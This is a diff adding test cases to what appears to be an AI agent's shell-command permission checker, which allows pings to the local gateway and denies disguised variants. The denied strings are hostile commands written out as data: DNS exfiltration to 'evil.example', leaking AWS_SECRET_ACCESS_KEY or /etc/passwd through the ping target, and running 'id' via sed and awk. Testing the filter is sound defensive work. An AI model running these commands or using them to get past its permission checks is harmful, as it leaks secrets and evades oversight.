@@ -1027,6 +1027,8 @@ test('AGENT-5267 T3: ping to local gateway IP read from route/arp is allowed whi
     'ping -c 1 $(ip route | awk \'/default/{print $3}\')',
     'GW=$(netstat -rn | awk \'/default/{print $2; exit}\') && ping -c 1 "$GW"',
     'ROUTER=$(ipconfig getoption en0 router) && ping -c 2 "$ROUTER"',
+    'GW=$(route -n get default | grep gateway: | awk -F ": " \'{print $2}\') && ping -c 1 "$GW"',
+    'GW=$(ip route | sed -n \'s/.*via \\([0-9.]*\\).*/\\1/p\' | head -n 1) && ping -c 1 "$GW"',
   ]) {
     assert.equal(decide(bash(cmd)).decision, 'allow', cmd);
   }
@@ -1043,6 +1045,23 @@ test('AGENT-5267 T3: ping to local gateway IP read from route/arp is allowed whi
     'GW=$(route -n get default | awk \'{print $2 ".evil.example"}\') && ping -c 1 "$GW"',
     'ping -c 1 "$(route -n | awk \'{print $1}\' \'/etc/passwd\')"',
     'GW=$(route -n get default); GW=$(sed -n 1p ~/notes.txt); ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'/gateway:/{print $2}\'); GW+=".evil.example"; ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'/gateway:/{print $2}\'); printf -v GW "%s.evil.example" "$GW"; ping -c 1 "$GW"',
+    'GW=$(route -n get default); printf -vGW "%s" "$AWS_SECRET_ACCESS_KEY"; ping -c 1 "$GW"',
+    'GW=$(route -n get default); for GW in bad.evil.example; do ping -c 1 "$GW"; done',
+    'GW=$(route -n get default); while read -r GW; do ping -c 1 "$GW"; done <<< "secret.evil.example"',
+    'GW=$(route -n get default); IFS=: read -r GW rest <<< "secret:x"; ping -c 1 "$GW"',
+    'ping -c 1 "$(route -n get default | grep -eroot \'/etc/passwd\')"',
+    'ping -c 1 "$(route -n get default | sed -e1p \'/etc/passwd\')"',
+    'ping -c 1 "$(route -n get default | grep -e x secrets)"',
+    'ping -c 1 "$(route -n get default | sed \'1e id\')"',
+    'ping -c 1 "$(route -n get default | sed \'s/.*/id/e\')"',
+    'ping -c 1 "$(route -n get default | gawk -e \'{print $1}\' \'/etc/passwd\')"',
+    'ping -c 1 "$(route -n get default | awk \'{getline x < "/etc/passwd"; print x}\')"',
+    'ping -c 1 "$(route -n get default | awk \'BEGIN{print ENVIRON["AWS_SECRET_ACCESS_KEY"]}\')"',
+    'ping -c 1 "$(route -n get default | awk \'BEGIN{system("id")}\')"',
+    'ping -c 1 "$(route -n get default | cut -d" " -f1 secrets)"',
+    'ping -c 1 "$(route -n get default | head -n1 1)"',
   ]) {
     const res = decide(bash(cmd));
     assert.equal(res.decision, 'deny', cmd);
